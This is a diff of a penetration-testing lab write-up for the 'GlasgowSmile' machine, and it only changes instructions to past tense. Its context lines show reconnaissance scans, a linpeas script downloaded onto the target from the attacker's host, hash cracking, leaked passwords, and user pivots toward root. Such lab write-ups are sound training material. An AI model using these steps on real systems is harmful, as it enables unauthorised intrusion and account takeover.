@@ -2,7 +2,7 @@
 
 ## Initial access
 
-Run `autorecon` to enumerate open ports and services:
+Ran `autorecon` to enumerate open ports and services:
 
 ```
 sudo autorecon 192.168.249.79
@@ -14,7 +14,7 @@ Open ports discovered:
 - **80** — HTTP (Apache httpd 2.4.38 ((Debian)))
   - `http://192.168.249.79/joomla/`
 
-Run `joomscan` against the Joomla installation:
+Ran `joomscan` against the Joomla installation:
 
 ```
 joomscan -u http://192.168.249.79/joomla/ --ec -r
@@ -71,7 +71,7 @@ Installed version : 3.1
 
 No exploits were found for Joomla version 3.7.3, `mailto` version 3.1 and `wrapper` version 3.1.
 
-Perform directory busting on `http://192.168.249.79/joomla/`:
+Performed directory busting on `http://192.168.249.79/joomla/`:
 
 ```
 feroxbuster -u http://192.168.249.79/joomla/ -w /usr/share/wordlists/seclists/Discovery/Web-Content/raft-medium-directories.txt -x php,html,txt,bak,old,conf,json,xml,cgi,pl,py -t 50 -n
@@ -99,7 +99,7 @@ http://192.168.249.79/joomla/cli/
 
 Explore `http://192.168.249.79/joomla/logs/` — returns 404.
 
-Perform directory busting on `http://192.168.249.79/joomla/logs/`:
+Performed directory busting on `http://192.168.249.79/joomla/logs/`:
 
 ```
 feroxbuster -u http://192.168.249.79/joomla/logs/ -w /usr/share/wordlists/seclists/Discovery/Web-Content/raft-medium-directories.txt -x php,html,txt,bak,old,conf,json,xml,cgi,pl,py -t 50 -n
@@ -109,7 +109,7 @@ Nothing interesting found.
 
 Explore `http://192.168.249.79/joomla/tmp/` — empty page.
 
-Perform directory busting on `http://192.168.249.79/joomla/tmp/`:
+Performed directory busting on `http://192.168.249.79/joomla/tmp/`:
 
 ```
 feroxbuster -u http://192.168.249.79/joomla/logs/ -w /usr/share/wordlists/seclists/Discovery/Web-Content/raft-medium-directories.txt -x php,html,txt,bak,old,conf,json,xml,cgi,pl,py -t 50 -n
@@ -186,7 +186,7 @@ Credit: [Lepton — PG Play GlasgowSmile](https://medium.com/@dumbangrydog/pg-pl
 
 ## Privilege escalation
 
-Upload `linpeas.sh` to the target. On the attacking machine, start a Python HTTP server:
+Uploaded `linpeas.sh` to the target. On the attacking machine, start a Python HTTP server:
 
 ```
 # Host
@@ -203,7 +203,7 @@ www-data@lab-pg-25-debian10-glasgowsmile-245-199:/tmp$ which wget
 www-data@lab-pg-25-debian10-glasgowsmile-245-199:/tmp$ wget http://192.168.45.189/linux/enum/linpeas.sh
 ```
 
-Run `linpeas.sh` to enumerate privilege escalation vectors:
+Ran `linpeas.sh` to enumerate privilege escalation vectors:
 
 ```
 www-data@lab-pg-25-debian10-glasgowsmile-245-199:/tmp$ chmod +x linpeas.sh
@@ -297,7 +297,7 @@ MariaDB [(none)]> select * from batjoke.taskforce;
 
 The `rob` entry has a base64-encoded password and there is a file `/home/rob/howtoberoot`, suggesting the need to pivot horizontally into the `rob` account.
 
-Perform password hash cracking:
+Performed password hash cracking:
 
 ```
 nano hash.txt
@@ -311,7 +311,7 @@ Looking at the database result again, all the other passwords are base64 encoded
 
 - `???AllIHaveAreNegativeThoughts???`
 
-Login as `rob`:
+Logged in as `rob`:
 
 ```
 www-data@lab-pg-25-debian10-glasgowsmile-245-199:/tmp$ su rob
@@ -377,7 +377,7 @@ drwxr-xr-x  4 penguin penguin 4096 Aug 25  2020 penguin
 drwxr-xr-x  2 rob     rob     4096 Aug 25  2020 rob
 ```
 
-Login as `abner`:
+Logged in as `abner`:
 
 ```
 rob@lab-pg-25-debian10-glasgowsmile-245-199:~$ su abner
@@ -386,7 +386,7 @@ abner@lab-pg-25-debian10-glasgowsmile-245-199:/home/rob$ whoami
 abner
 ```
 
-Run `linpeas.sh` as `abner`:
+Ran `linpeas.sh` as `abner`:
 
 ```
 ══════════╣ Interesting writable files owned by me or writable by everyone (not in Home) (max 200) (T1574.009,T1574.010)
@@ -436,7 +436,7 @@ My dear penguins, we stand on a great threshold! It's okay to be scared; many of
 scf4W7q4B4caTMRhSFYmktMsn87F35UkmKttM5Bz
 ```
 
-Login as `penguin`:
+Logged in as `penguin`:
 
 ```
 abner@lab-pg-25-debian10-glasgowsmile-245-199:~$ su penguin
@@ -500,7 +500,7 @@ penguin@lab-pg-25-debian10-glasgowsmile-245-199:/tmp$ ./pspy64
 
 `root` executes `/home/penguin/SomeoneWhoHidesBehindAMask/.trash_old` every minute.
 
-Run `linpeas.sh` as `penguin`:
+Ran `linpeas.sh` as `penguin`:
 
 ```
 ══════════╣ SUID - Check easy privesc, exploits and write perms (T1548.001)
